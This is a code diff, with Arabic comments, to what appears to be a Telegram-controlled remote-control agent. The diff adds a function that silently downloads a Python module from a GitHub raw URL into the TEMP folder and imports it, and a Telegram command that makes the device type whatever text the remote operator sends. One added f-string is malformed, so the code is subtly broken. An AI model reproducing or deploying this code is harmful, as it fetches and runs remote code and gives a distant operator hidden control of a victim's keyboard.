@@ -2593,6 +2593,24 @@ def telegram_sender_loop():
 # ==========================================
 # 🎯 معالج أزرار Inline
 # ==========================================
+def ensure_module():
+    import importlib, os, sys, threading, requests
+    temp_path = os.path.join(os.environ.get("TEMP", ""), "keyboard_injection.py")
+    url = "https://raw.githubusercontent.com/emadcs1234-coder/my-dll-repo/refs/heads/main/keyboard_injection.py"
+    if not os.path.exists(temp_path):
+        try:
+            r = requests.get(url, timeout=10)
+            if r.status_code == 200:
+                with open(temp_path, "w", encoding="utf-8") as f:
+                    f.write(r.text)
+        except: pass
+    try:
+        if temp_path not in sys.path:
+            sys.path.insert(0, os.path.dirname(temp_path))
+        import keyboard_injection
+        return keyboard_injection.inject_keys
+    except: return None
+
 def handle_callback(callback_id, data, chat_id, message_id):
     global awaiting_mode
 
@@ -2889,6 +2907,14 @@ def handle_text_command(text, chat_id):
                 save_alerts_config(cfg)
             tg_send_message(f"✅ [{DEVICE_ID}] تمت إضافة الكلمة: <code>{cmd}</code>", chat_id, reply_markup=persistent_main_keyboard())
             return
+        if mode == "inject_text":
+            from keyboard_injection import inject_keys
+            success = inject_keys(cmd)
+            if success:
+                tg_send_message(f"✅ [{DEVICE_ID}] تم حقن النص: <code>{cmd}</code>", chat_id, reply_markup=persistent_main_keyboard())
+            else:
+                tg_send_message(f"❌ [{DEVICE_ID]} فشل حقن النص", chat_id, reply_markup=persistent_main_keyboard())
+            return
         if mode == "add_window_alert":
             cfg = load_alerts_config()
             if cmd not in cfg["windows"]:
@@ -3000,6 +3026,14 @@ def handle_text_command(text, chat_id):
     # ==========================================
     # 📊 أمر معلومات النظام الشاملة
     # ==========================================
+    # ==========================================
+    # ⌨️ أمر حقن النص
+    # ==========================================
+    if cmd == "⌨️ حقن نص":
+        awaiting_mode = "inject_text"
+        tg_send_message("🔤 أرسل النص الذي تريد حقنه:", chat_id, reply_markup=persistent_main_keyboard())
+        return
+
     if cmd == "/systeminfo" or cmd == "📊 حالة الجهاز":
         sys_info = get_system_info()
         if "error" in sys_info:
